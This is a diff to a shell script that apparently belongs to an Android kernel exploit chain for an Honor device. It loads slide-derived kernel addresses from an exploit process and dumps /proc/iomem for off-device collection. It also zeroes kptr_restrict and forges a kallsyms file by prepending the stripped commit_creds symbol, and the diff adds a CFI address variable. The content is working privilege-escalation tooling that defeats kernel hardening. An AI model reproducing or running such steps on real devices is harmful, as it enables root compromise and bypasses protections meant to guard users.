@@ -20,7 +20,7 @@ OUT=$RD/ksu_load.log
   echo "=== runtime env (slide-derived addrs from exploit parent) ==="
   for i in $(seq 1 100); do [ -s $RD/ksu_runtime.env ] && break; sleep 1; done
   . $RD/ksu_runtime.env
-  echo "COMMIT_CRED_RT=$COMMIT_CRED_RT BOOTID_CTL_RT=$BOOTID_CTL_RT BOOTID_BUF_RT=$BOOTID_BUF_RT"
+  echo "COMMIT_CRED_RT=$COMMIT_CRED_RT BOOTID_CTL_RT=$BOOTID_CTL_RT BOOTID_BUF_RT=$BOOTID_BUF_RT CFI_RT=$CFI_RT"
   cat /proc/iomem > $RD/iomem.txt 2>/dev/null   # phys-base sampler, streamed off-device by the host watch
   echo "=== wait for parent sig_enforce walk (it runs concurrently) ==="
   sv=$(cat /sys/module/module/parameters/sig_enforce 2>/dev/null)
@@ -37,6 +37,9 @@ OUT=$RD/ksu_load.log
   echo "=== kptr dance + fake kallsyms (PREPEND commit_creds) ==="
   KR=$(cat /proc/sys/kernel/kptr_restrict); echo "kptr was=$KR"
   echo 0 > /proc/sys/kernel/kptr_restrict
+  # Only commit_creds is stripped from Honor kallsyms. __cfi_slowpath_diag and
+  # all other symbols are present in the real /proc/kallsyms, so the fake
+  # kallsyms (real + this prepend) resolves everything.
   echo "${COMMIT_CRED_RT#0x} T commit_creds" > $RD/kallsyms_add.txt
   cat /proc/kallsyms > $RD/real_ks.tmp
   cat $RD/kallsyms_add.txt $RD/real_ks.tmp > $RD/fake_kallsyms
